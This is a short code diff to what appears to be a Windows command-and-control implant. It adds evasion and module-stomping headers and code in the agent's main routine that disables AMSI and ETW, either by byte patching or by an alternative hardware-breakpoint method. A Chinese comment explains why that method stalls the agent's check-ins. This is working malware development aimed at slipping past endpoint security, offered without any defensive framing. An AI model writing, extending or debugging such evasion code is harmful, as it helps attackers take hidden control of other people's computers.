@@ -5,6 +5,8 @@
 #include "Commander.h"
 #include "utils.h"
 #include "Crypt.h"
+#include "Evasion.h"
+#include "Stomper.h"
 #include "WaitMask.h"
 #include "Boffer.h"
 #include "Connector.h"
@@ -165,7 +167,17 @@ DWORD WINAPI AgentMain(LPVOID lpParam)
 	if (!AntiEmulationOk())
 		return 0;
 
+	/* 默认走字节补丁（已验证可用）。
+	   patchless（VEH + DR0/DR1）已实现但默认不启用：
+	   当前实现在 ArmBreakpoints 里用 RtlCaptureContext + NtContinue 装 DR，
+	   会在同一栈帧里恢复执行导致自旋（实测表现为：进程存活但不再上线）。
+	   修正方向：改由独立线程/VEH 上下文装 DR，再打开 -DENABLE_PATCHLESS_AMSI。 */
+#ifdef ENABLE_PATCHLESS_AMSI
+	if (!PatchlessAmsiEtw())
+		PatchEtwAmsi();
+#else
 	PatchEtwAmsi();
+#endif
 
 	g_Agent = new Agent();
 
